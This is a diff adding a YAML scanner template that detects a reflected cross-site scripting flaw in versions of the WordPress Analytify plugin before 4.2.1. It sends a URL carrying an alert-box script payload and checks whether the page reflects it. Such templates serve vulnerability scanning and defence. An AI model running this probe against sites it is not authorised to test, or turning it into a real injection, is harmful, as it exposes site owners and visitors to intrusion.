@@ -1,0 +1,35 @@
+id: analytify-plugin-xss
+info:
+  name: Analytify <4.2.1 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wp
+  - wordpress
+  - analytify
+  - wpscan
+  - wp-plugin
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/aa404bb?a</script><script>alert(/XSS/)</script>'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - text/javascript">alert(/XSS/)</script>
+    - wp-analytify
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 404
+fingerprint:
+  technologies:
+  - wordpress
